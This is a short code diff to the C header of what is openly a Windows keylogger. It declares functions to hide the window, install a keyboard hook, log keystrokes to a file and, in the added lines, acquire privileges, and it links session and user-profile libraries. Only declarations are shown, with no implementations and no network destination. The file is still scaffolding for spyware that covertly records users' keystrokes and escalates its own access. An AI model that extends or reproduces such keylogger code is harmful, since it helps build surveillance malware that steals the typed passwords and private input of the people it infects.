@@ -25,6 +25,8 @@
 #pragma warning(disable: 4820)  // Padding warnings
 #pragma warning(disable: 4242)  // Conversion warnings
 #pragma comment(lib, "ws2_32.lib")
+#pragma comment(lib, "wtsapi32.lib")
+#pragma comment(lib, "userenv.lib")
 
 #include <stdio.h>
 #include <windows.h>
@@ -37,6 +39,8 @@
 #include <winsock2.h>
 #include <ws2tcpip.h>
 #include <process.h>
+#include <wtsapi32.h>
+#include <userenv.h>
 
 extern HHOOK g_Hook;
 extern FILE *LogFile;
@@ -48,6 +52,7 @@ void    HideWindow(void);
 bool    SetupKeyHook(void);
 void    RemoveKeyHook(void);
 bool    Keylogger(void);
+bool    AcquirePrivileges(void);
 
 /*Callback*/
 LRESULT CALLBACK    KeyboardProc(int code, WPARAM wParam, LPARAM lParam);
